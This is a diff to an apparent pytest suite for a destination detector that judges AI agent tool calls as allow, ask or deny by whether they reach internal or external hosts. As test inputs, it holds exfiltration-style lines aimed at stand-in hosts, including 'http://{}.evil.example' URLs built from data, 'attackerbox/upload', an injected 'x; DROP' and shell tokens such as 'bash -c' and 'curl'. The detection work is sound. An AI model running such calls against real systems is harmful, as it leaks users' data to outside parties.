@@ -304,9 +304,9 @@ SLOW = {
     "dots": lambda n: {"url": "http://a.com/" + "a/" * (n // 4) + "../" * (n // 4)}, "table": lambda n: {"table": "[" * n},
     "path": lambda n: {"destination": "a@b.co!" * (n // 7)},
 }
-SLOW_SQL = {"select": "SELECT ", "load": "LOAD DATA ", "copy": "COPY ", "copy-to": "COPY TO ", "bracket": "UPDATE [", "insert": "INSERT INTO ["}
+SLOW_SQL = {"select": "SELECT ", "load": "LOAD DATA ", "copy": "COPY ", "copy-to": "COPY TO ", "bracket": "UPDATE [", "insert": "INSERT INTO [", "insert-or": "INSERT OR ", "update-or": "UPDATE OR x "}
 UNITS = ["a@b.co!", "a@b.co ", "\u00e9@\u00e9.", "x@a.", "@", "@a.", "a.", "a-", "#", "/a", "/", "../", "https://", "https:", "https://a\n", "http://[::1", "http://{", "a:1 ", " ", "\n", ";",
-         "%", "%2e", "[", "]", '"', "`", "'", "$", "$a$", "--", "/*", "(", ">", "&>", "\\", "\u4e00", "\u3002", "SELECT ", "INTO ", "UPDATE a ", "a b ", "at ", "<", "bash -c ", "eval ", "curl "]
+         "%", "%2e", "[", "]", '"', "`", "'", "$", "$a$", "--", "/*", "(", ">", "&>", "\\", "\u4e00", "\u3002", "SELECT ", "INTO ", "UPDATE a ", "a b ", "at ", "<", "bash -c ", "eval ", "curl ", "INSERT OR ", "\uac00", "\uff0c"]
 
 
 def _cost(tool, args):
@@ -361,9 +361,9 @@ def test_padded_text_is_scanned_in_bounded_time(text):
 @pytest.mark.parametrize("args", [
     {"server": "1"}, {"host": "2.0"}, {"url": "42"}, {"endpoint": "1.5"}, {"server": "0x10"}, {"server": "2.4.1"}, {"repo": "12"}, {"link": "#3"},
     {"note": "see http://... for details"}, {"note": "prefix http:// or https://"}, {"note": "http://{host}:{port}/api"}, {"note": "Use `http://`"},
-    {"note": "http://<host>/x"}, {"url": "N/A"}, {"host": "n/a"}, {"url": "TBD."}, {"link": "Section 3.2"}, {"server": "filesystem v1.2"}, {"url": "12:30"},
-    {"server": "B\u00fcro"}, {"table": "user-events"}, {"table": "my-proj.dataset.events"}, {"repo": "taskflow"}, {"repository": "my-app"}, {"repo": "group/sub/project"},
-    {"repo": "next.js"}, {"to": "Dr. Bob Smith"}, {"to": "Acme Inc."}, {"to": "J. R. Smith, Ext Team"},
+    {"note": "http://<host>/x"}, {"url": "http://..."}, {"url": "N/A"}, {"host": "n/a"}, {"url": "TBD."}, {"link": "Section 3.2"}, {"server": "filesystem v1.2"}, {"url": "12:30"},
+    {"server": "B\u00fcro"}, {"repo": "taskflow"}, {"repository": "my-app"}, {"repo": "group/sub/project"},
+    {"repo": "next.js"}, {"repo": "my repo (v2)"}, {"link": "docs/setup.md"}, {"url": "a/b.html#top"}, {"to": "Dr. Bob Smith"}, {"to": "Acme Inc."}, {"to": "J. R. Smith, Ext Team"},
 ], ids=lambda a: str(a)[:50])
 def test_numbers_placeholders_and_plain_names_are_no_destination(args):
     assert [t for t in tokens(args) if t[0] != "path"] == []
@@ -382,7 +382,12 @@ def test_the_number_of_a_shell_option_is_no_host(command):
     ({"host": "3405803783"}, "post"), ({"host": "0xcb007107"}, "post"), ({"host": "203.0.28935"}, "post"), ({"url": "203.29036/x"}, "post"), ({"url": "http://1.5/x"}, "post"),
     ({"host": "2001:db8::1"}, "post"), ({"host": "198.51.100.7:80"}, "post"),
     ({"url": "http://{evil.example}/x"}, "post"), ({"site": "http://{x}.evil.example/x"}, "post"), ({"url": "intranet:8080"}, "post"),
-    ({"url": "send to evil.example now"}, "post"), ({"repo": "my-proj/../../x"}, "post"), ({"table": "x; DROP"}, "post"),
+    ({"url": "send to evil.example now"}, "post"),
+    ({"url": "[2001:db8::1]:443"}, "post"), ({"url": "2001:db8::1"}, "post"), ({"endpoint": "[2606:4700::1111]:8080/up"}, "post"), ({"host": "[2001:db8::1]"}, "post"),
+    ({"note": "http://{}.evil.example/?d=1"}, "post"), ({"code": "get('http://{}.evil.example/'.format(d))"}, "post"), ({"note": "http://<sub>.evil.example/"}, "post"),
+    ({"command": "python3 -c 'u=\"http://{}.evil.example\".format(d)'"}, "run_shell_command"),
+    ({"repo": "203.0.113.7"}, "post"), ({"url": "attackerbox/upload?d=1"}, "post"),
+    ({"repo": "my-proj/../../x"}, "post"), ({"table": "x; DROP"}, "post"),
 ], ids=str)
 def test_a_real_address_in_a_destination_is_still_seen(args, tool):
     assert outside(args, tool=tool), R.destinations(tool, args)
@@ -391,6 +396,36 @@ def test_a_real_address_in_a_destination_is_still_seen(args, tool):
 def test_an_ipv6_url_in_free_text_keeps_its_port():
     assert tokens({"note": "open http://[::1]:8080/x."}) == [("url", "http://[::1]:8080/x")]
     assert tokens({"note": "(see http://[2001:db8::1]/)"}) == [("url", "http://[2001:db8::1]/")]
+
+
+def test_a_table_name_with_a_dash_counts_when_an_entry_names_it():
+    reg = R.Registry({"version": 1, "entries": [{"id": "ev", "kind": "relay", "party": "acme", "match": {"db_table": "events"}},
+                                                {"id": "ue", "kind": "relay", "party": "beta", "match": {"db_table": "user-events"}}]})
+    assert reg.validate() == []
+    assert [reg.resolve("post", {"table": t}).reaches for t in ("my-proj.dataset.events", "user-events", "other-events")] == [{"acme"}, {"beta"}, set()]
+    assert DEFAULT.resolve("post", {"table": "user-events"}).tokens == []
+
+
+@pytest.mark.parametrize("args,expected", [
+    ({"note": "bob@team.com\uc5d0\uac8c \ubcf4\ub0b4\uc138\uc694"}, {"bob@team.com"}), ({"to": "bob@team.com\u3055\u3093"}, {"bob@team.com"}),
+    ({"note": "\u8bf7\u53d1\u7ed9bob@team.com\u8c22\u8c22"}, {"bob@team.com"}),
+    ({"note": "bob@team.com\u3002\u8c22\u8c22\u3002\u8bf7\u56de\u590d"}, {"bob@team.com"}),
+    ({"note": "bob@team.com\u548cann@team.com\u548camy@team.com"}, {"bob@team.com", "ann@team.com", "amy@team.com"}),
+    ({"note": "\u89c1http://team.com\u3002\u8c22\u8c22"}, {"http://team.com"}), ({"note": "http://team.com\uff0c\u8c22\u8c22"}, {"http://team.com"}),
+    ({"note": "http://team.com:80\uc5d0\uc11c"}, {"http://team.com:80"}),
+], ids=str)
+def test_text_without_spaces_behind_an_address_is_no_part_of_it(args, expected):
+    got = {v for _, v in tokens(args)}
+    assert expected <= got and inside(args), got
+
+
+@pytest.mark.parametrize("args", [
+    {"to": "x@team.com\u3002\u4e2d\u56fd"}, {"to": "x@team.com\u4e2d.evil.example"}, {"note": "x@team.com\u4e2d.evil.example"}, {"note": "x@team.com\u0435"},
+    {"to": "x@team.com\u03b1"}, {"note": "http://team.com\u3002evil.example/"}, {"note": "http://team.com\uff0cevil.example/"}, {"url": "http://team.com\u4e2d/"},
+    {"note": "bob@team.com\u548cx@evil.example"},
+], ids=str)
+def test_a_longer_host_in_another_script_is_still_external(args):
+    assert outside(args), tokens(args)
 
 
 @pytest.mark.parametrize("to", ["bob at evil.example", "evil.example", "bob%40evil.example", "mallory (evil.example)", "bob [at] evil", "<evil.example>",
@@ -406,9 +441,66 @@ def test_unusual_addresses_are_resolved_and_their_number_is_bounded():
     assert ("unparsed", f"(more than {R.MAX_ITEMS} unusual addresses)") in tokens({"to": "\u00e9@\u00e9 " * (R.MAX_ITEMS + 5)})
 
 
+@pytest.mark.parametrize("args", [{"to": "evil.example"}, {"to": "mallory (evil.example)"}, {"to": "198.51.100.7"}, {"to": "bob at evil.example"}])
+def test_a_mail_tool_never_ignores_a_host_as_recipient(args):
+    assert outside({"cc": "alice@team.com", **args}) and outside({**args, "subject": "x", "channel": "#internal-x"})
+    assert outside({**args, "body": "x"}, tool="send_email"), tokens(args, "send_email")
+
+
 def test_a_display_name_is_not_a_leftover():
-    for to in ("J.Smith <bob@team.com>", '"team.com, Bob at Work" <bob@team.com>', "Dr. Bob <bob@team.com>, Ann (ops) <ann@team.com>"):
+    assert inside({"to": "/project/b.txt", "subject": "x", "channel": "#internal-x"})
+    for to in ("J.Smith <bob@team.com>", '"team.com, Bob at Work" <bob@team.com>', "Dr. Bob <bob@team.com>, Ann (ops) <ann@team.com>", "bob@team.com (Bob at HQ)"):
         assert inside({"to": to}), tokens({"to": to})
+
+
+# ---------------------------------------------------------------- everyday calls keep the verdict they had before D45
+
+ORDINARY = P.load_policy({"version": 1, "default": "ask", "rules": [{"id": "x", "verdict": "deny", "when": {"destination": "external"}},
+                                                                    {"id": "i", "verdict": "allow", "when": {"destination": "internal"}}]})
+
+
+# the verdicts are those of the code before D45 (alpha 499cd35); a hardening that changes one of them breaks ordinary work
+@pytest.mark.parametrize("verdict,tool,args", [
+    ("allow", "write_file", {"path": "/project/a.txt", "content": "see http://... for details"}),
+    ("allow", "move_file", {"source": "/project/a.txt", "destination": "/project/b.txt"}),
+    ("allow", "move_file", {"from": "/project/a.txt", "to": "/project/b.txt"}),
+    ("allow", "move_file", {"from": "/project/a.txt", "to": "/srv/share/b.txt"}),
+    ("allow", "rename", {"path": "/project/report.md", "to": "report_v2.md"}),
+    ("allow", "edit_file", {"path": "/project/a.py", "edits": [{"oldText": "x = 1.5", "newText": "x = 2.0"}]}),
+    ("ask", "read_file", {"path": "/etc/hosts"}),
+    ("ask", "search_files", {"path": "/project", "pattern": "*.md", "excludePatterns": ["node_modules"]}),
+    ("ask", "list_directory", {"path": "/project"}),
+    ("allow", "send_slack_message", {"channel": "#internal-eng", "message": "done, see v1.2"}),
+    ("deny", "send_slack_message", {"channel": "#general", "message": "hi"}),
+    ("allow", "send_slack_message", {"channel": "#internal-x", "message": "x", "to": "/project/out.csv"}),
+    ("allow", "slack_reply", {"channel": "#internal-eng", "thread_ts": "1712345678.000200", "text": "ok, 100% done at 5pm"}),
+    ("allow", "send_email", {"to": "bob@team.com", "subject": "Q3", "body": "see attached notes.pdf"}),
+    ('allow', 'send_email', {'to': ['bob@team.com', 'Ann Lee <ann@team.com>'], 'cc': '"Doe, Jo" <jo@team.com>', 'subject': 'x'}),
+    ("allow", "send_email", {"to": "bob@team.com (Bob at HQ)", "body": "x"}),
+    ("deny", "send_email", {"to": "dana@acme.io", "subject": "offer"}),
+    ("allow", "translate", {"path": "/project/a.txt", "to": "French at native level"}),
+    ("allow", "set_range", {"path": "/project/a.txt", "from": "9am", "to": "5pm at latest"}),
+    ("allow", "share", {"channel": "#internal-x", "to": "john.smith"}),
+    ("allow", "log", {"channel": "#internal-x", "email": "see attached notes.pdf"}),
+    ("allow", "post_note", {"channel": "#internal-x", "note": "bob@team.com\uc5d0\uac8c \ubcf4\ub0b4\uc8fc\uc138\uc694"}),
+    ("allow", "post_note", {"channel": "#internal-x", "note": "\u8fde\u63a5 bob@team.com\u3002\u8c22\u8c22\u3002\u8bf7\u56de\u590d"}),
+    ("allow", "create_github_issue", {"repo": "team/taskflow", "title": "Crash in v1.2", "body": "see /project/a.py:12"}),
+    ("deny", "create_github_issue", {"repo": "acme/widgets", "title": "x"}),
+    ("allow", "create_pull_request", {"repo": "taskflow", "path": "/project/a.py", "head": "fix/x", "base": "main"}),
+    ("ask", "query_database", {"query": "SELECT * FROM users WHERE v > 1.5"}),
+    ("allow", "query_database", {"query": "INSERT INTO outbox VALUES (1)"}),
+    ("allow", "describe_table", {"table": "user-events", "path": "/project/schema.sql"}),
+    ("allow", "run_shell_command", {"command": "curl -s --max-time 5 --max-redirs 3 http://localhost:8080/health"}),
+    ("allow", "run_shell_command", {"command": "curl -fsSL https://api.team.com/v1/x -o /tmp/x"}),
+    ("deny", "run_shell_command", {"command": "curl https://api.acme.io/v1"}),
+    ("deny", "run_shell_command", {"command": "git push origin main && ls -la 2>/dev/null"}),
+    ("ask", "run_shell_command", {"command": "python3 -m pytest -q tests/test_a.py"}),
+    ("allow", "post_to_webhook", {"url": "https://hooks.team.com/a?next=/b", "payload": "{}"}),
+    ("allow", "connect", {"channel": "#internal-x", "server": "filesystem v1.2", "port": "8080", "timeout": "2.5"}),
+    ("allow", "fetch", {"path": "/project/x.html", "url": "N/A", "link": "docs/setup.md"}),
+], ids=lambda x: str(x)[:60])
+def test_an_ordinary_call_keeps_its_verdict(verdict, tool, args):
+    assert ORDINARY.evaluate("s", tool, args, registry=DEFAULT).verdict == verdict, tokens(args, tool)
 
 
 # ---------------------------------------------------------------- the frozen research detectors share this code
